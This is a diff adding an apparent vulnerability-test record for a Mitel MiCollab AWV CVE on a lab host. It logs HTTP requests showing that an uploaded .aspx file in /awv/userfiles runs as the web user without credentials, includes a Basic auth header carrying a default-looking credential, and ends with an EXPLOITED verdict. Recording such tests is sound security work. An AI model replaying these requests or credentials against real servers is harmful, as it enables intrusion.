@@ -1,0 +1,52 @@
+{
+ "arm": "vuln",
+ "cve": "CVE-2026-155111",
+ "steps": [
+  {
+   "body_text": "<html><head><title>Mitel MiCollab - Audio, Web and Video Conferencing</title></head>\n<body><h1>Mitel MiCollab</h1>\n<p>Audio, Web and Video Conferencing 10.3.0.18</p>\n<p><a href=\"/awv/userfiles/\">userfiles</a></p></body></html>\n",
+   "bytes": 227,
+   "headers": {},
+   "label": "public-page",
+   "method": "GET",
+   "request": "/awv/",
+   "response_headers": {
+    "Content-Type": "text/html"
+   },
+   "sha256": "b6569c77c4499d343bdc71bf51a320a6a4beca9dbb0b372a7fc53160b0fe07a8",
+   "status": 200
+  },
+  {
+   "body_text": "<html><head><title>AWV</title></head><body>\ncontent: /awv/userfiles/x.aspx\nexecuted as: uid=500(www) gid=500(www) groups=500(www)\n</body></html>\n",
+   "bytes": 145,
+   "headers": {},
+   "label": "staged-content-anonymous",
+   "method": "GET",
+   "request": "/awv/userfiles/x.aspx",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "MiCollab AWV 10.3.0.18"
+   },
+   "sha256": "4c8ac7a9c015a242412a51c7bc450f65a85e1e5161988a10cec09c467658cee7",
+   "status": 200
+  },
+  {
+   "body_text": "<html><head><title>AWV</title></head><body>\ncontent: /awv/userfiles/x.aspx\nexecuted as: uid=500(www) gid=500(www) groups=500(www)\n</body></html>\n",
+   "bytes": 145,
+   "headers": {
+    "Authorization": "Basic bWl0ZWw6bWl0ZWw="
+   },
+   "label": "staged-content-authenticated",
+   "method": "GET",
+   "request": "/awv/userfiles/x.aspx",
+   "response_headers": {
+    "Content-Type": "text/html",
+    "Server": "MiCollab AWV 10.3.0.18"
+   },
+   "sha256": "4c8ac7a9c015a242412a51c7bc450f65a85e1e5161988a10cec09c467658cee7",
+   "status": 200
+  }
+ ],
+ "target": "http://10.20.0.226:8178",
+ "verdict": "EXPLOITED",
+ "why": "the pre-staged content came back for a request that carried no credential (145 bytes, sha256 4c8ac7a9c015a242), while the same path with this deployment's credential answered awv-staged(/awv/userfiles/x.aspx) (145 bytes, sha256 4c8ac7a9c015a242): the anonymous request is what the fix removes, so on this arm the insecure default is present"
+}
